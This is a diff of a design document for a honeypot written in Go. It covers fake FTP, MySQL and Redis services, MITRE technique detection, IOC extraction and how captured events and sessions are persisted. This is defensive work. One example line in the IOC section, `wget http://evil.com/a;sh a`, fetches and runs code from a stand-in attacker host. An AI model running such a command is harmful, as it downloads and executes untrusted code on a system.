@@ -19,8 +19,9 @@ internal/
 ├── mysqld/         # MySQL (binary wire protocol, greeting, auth, queries)
 ├── redisd/         # Redis (RESP reader with limits, fake keyspace)
 ├── netutil/        # Accept loop with timeouts and a panic guard, used by all but HTTP
-├── event/          # Publisher, fan-out pub/sub bus, worker pool processor, forwarder
+├── event/          # Publisher, fan-out pub/sub bus, worker pool processor, forwarder, storage
 ├── store/          # PostgreSQL (pgxpool) + Redis streaming
+├── outage/         # Tells an outage of PostgreSQL from a mistake, repeats writes until it is over
 ├── mitre/          # ATT&CK technique index + sliding window detector
 ├── intel/          # IOC extraction, SSH/HTTP fingerprinting, STIX, blocklists
 ├── api/            # Chi REST router + WebSocket handler
@@ -108,7 +109,7 @@ Neither the port nor the address can be left to chance. Docker forwards only por
 
 Active mode stays unsupported on purpose. With `PORT`, the client names an address and the server connects to it, so an attacker could make the honeypot open connections to any host. The reply is `502 Command not implemented`.
 
-For file uploads (STOR), the honeypot accepts up to 1MB of data on the data channel. `uploadEvent` in upload.go publishes an event with the name, size, SHA-256, MD5, and MIME type, so you can look the hash up in a malware database. The content travels with the event in `Event.File`, which is left out of the JSON, and the processor stores it in the `captured_files` table. The hash of an incomplete file matches no other copy, so an upload that was cut short is marked as `truncated`.
+For file uploads (STOR), the honeypot accepts up to 1MB of data on the data channel. `uploadEvent` in upload.go publishes an event with the name, size, SHA-256, MD5, and MIME type, so you can look the hash up in a malware database. The content travels with the event in `Event.File`, which is left out of the JSON, and `SaveRecord` stores it in the `captured_files` table together with the event. The hash of an incomplete file matches no other copy, so an upload that was cut short is marked as `truncated`.
 
 ## Building the Redis Honeypot
 
@@ -154,15 +155,15 @@ Most addresses connect once and never return, and an attacker with an IPv6 netwo
 
 The detector uses a mutex to protect the per-IP state map, since events from different services arrive on different goroutines.
 
-`Detect` returns `[]*types.MITREDetection` rather than plain technique ID strings. Each object is fully populated: session ID, technique ID, tactic resolved from the embedded index (`reconnaissance`, `credential-access`, `execution`, etc.), confidence (100 for all rule matches), source IP, service type, the triggering event type as evidence, and detection timestamp. The processor uses these objects two ways: technique IDs are appended to the event's `Tags` slice so they survive in the event record for filtering, and each detection is persisted to the `mitre_detections` table via `InsertDetection` so the MITRE heatmap has real data to render.
+`Detect` returns `[]*types.MITREDetection` rather than plain technique ID strings. Each object is fully populated: session ID, technique ID, tactic resolved from the embedded index (`reconnaissance`, `credential-access`, `execution`, etc.), confidence (100 for all rule matches), source IP, service type, the triggering event type as evidence, and detection timestamp. These objects are used in two ways. The processor appends the technique IDs to the event's `Tags` slice, so they survive in the event record for filtering. It also leaves the detections in `Event.Detections`, and `SaveRecord` stores each of them in the `mitre_detections` table, so the MITRE heatmap has real data to render.
 
 The list of techniques in index.go fills the heatmap. It holds exactly what the rules can report, and `TestCatalogHoldsWhatTheDetectorReports` fails when the two differ. If you add a rule, add its technique to the list and to the table in the README.
 
 ## IOC Extraction
 
-The processor hands every event to `intel.Extractor`. The source address becomes an IOC if it is public. URLs are found with a regular expression in the text that the attacker wrote: shell commands, SQL and Redis commands, and the path, query, and body of web requests. Commands were written for a shell, so a URL in them ends where a shell would end the word. In `wget http://evil.com/a;sh a` it is `http://evil.com/a`. A single `&` ends it as well, because it sends the download to the background and starts the next command, but not if the URL is in quotes. A web request is different. There `&` separates the parameters of a URL and is part of it. One event yields at most 16 URLs, and none above 2,048 characters, because PostgreSQL cannot index values much longer than that.
+The storage workers hand every event to `intel.Extractor`. The source address becomes an IOC if it is public. URLs are found with a regular expression in the text that the attacker wrote: shell commands, SQL and Redis commands, and the path, query, and body of web requests. Commands were written for a shell, so a URL in them ends where a shell would end the word. In `wget http://evil.com/a;sh a` it is `http://evil.com/a`. A single `&` ends it as well, because it sends the download to the background and starts the next command, but not if the URL is in quotes. A web request is different. There `&` separates the parameters of a URL and is part of it. One event yields at most 16 URLs, and none above 2,048 characters, because PostgreSQL cannot index values much longer than that.
 
-`UpsertIOCs` writes the IOCs of an event in one transaction, sorted by type and value. The order matters because four workers write at the same time. If two of them see the same two URLs and lock the rows in opposite order, each waits for the other, and PostgreSQL has to cancel one of them.
+`UpsertIOCs` writes the IOCs of an event sorted by type and value, and `SaveRecord` always writes them before the attacker. The order matters because four workers write at the same time, each in a transaction of its own. If two of them see the same two URLs and lock the rows in opposite order, each waits for the other, and PostgreSQL has to cancel one of them.
 
 ## STIX Export
 
@@ -196,15 +197,15 @@ The `default` case means if the channel is full, the event is dropped for that s
 
 The size check covers the other way to run out of room. A channel of 10,000 events is harmless while events are small, but a single event can hold a megabyte of attacker input. `offer` first subtracts the events the subscriber has already taken, then drops the new one if the queue would hold more than 32 MiB.
 
-`runServe` in `cli/serve.go` empties the queues when the process is asked to stop. It stops the services first and waits for their connections to end, then closes the bus. Requests to the dashboard API get two seconds to finish. The workers do not see the signal. They run until the closed channel is empty, for at most ten seconds, so the last thing an attacker did before a restart is stored too.
+`runServe` in `cli/serve.go` empties the queues when the process is asked to stop. It stops the services first and waits for their connections to end, then closes the bus, and the records as soon as the processor has emptied the bus. Requests to the dashboard API get two seconds to finish. The workers do not see the signal. They run until the closed channel is empty, for at most ten seconds, so the last thing an attacker did before a restart is stored too. Only if the database is away at that moment is the rest lost, and the log says how many events that were.
 
 ## Session Tracking
 
 The `session.Tracker` is a thread-safe in-memory map from session ID to `types.Session`. It uses an `RWMutex` with read locks for lookups and write locks for mutations.
 
-Persistence is wired through two callbacks registered at startup in `serve.go`, and both hand the session to a `session.Journal`. `SetOnStart` fires when `Start()` creates a new session, which writes the initial record (IP, port, service type, start time) to PostgreSQL before the attacker has even authenticated. `SetOnEnd` fires when `End()` removes the session, which writes the final state: command count, username, client version, and end timestamp. `SaveSession` is an upsert, so if the first write is lost, the second one still stores the whole session.
+Persistence is wired through two callbacks registered at startup in `serve.go`, and both hand the session to a `session.Journal`. `SetOnStart` fires when `Start()` creates a new session, which writes the initial record (IP, port, service type, start time) to PostgreSQL before the attacker has even authenticated. `SetOnEnd` fires when `End()` removes the session, which writes the final state: command count, username, client version, and end timestamp. `SaveSession` is an upsert, so a session can be written any number of times, and the last write has all of it. A session that has ended is not changed any more, so a start that arrives late does not open it again.
 
-The journal exists because of when `SetOnStart` fires: before the client has received a single byte. If the callback wrote to PostgreSQL itself, a database that hangs would silence every honeypot at once. `Journal.Record` only puts a copy of the session into a queue, and one background goroutine writes it. One goroutine is enough, and it keeps the order, so the end of a session is never overwritten by its start.
+The journal exists because of when `SetOnStart` fires: before the client has received a single byte. If the callback wrote to PostgreSQL itself, a database that hangs would silence every honeypot at once. `Journal.Record` only puts a copy of the session into a queue, and one background goroutine writes it. One goroutine is enough, and it keeps the order, so the end of a session is never overwritten by its start. If the database is away, or a write hangs for longer than 30 seconds, this goroutine writes the same session again until it is stored, while the others wait in the queue.
 
 During a session, services call `IncrCommandCount()` and `SetLogin()` to accumulate state in the in-memory struct. MITRE techniques are not part of it. The processor classifies events in the background, often after the session has ended, so the store reads the techniques of a session from `mitre_detections` when somebody asks for it. When the connection closes, `End()` removes the session from the map and fires `onEnd` with the mutex already released.
 
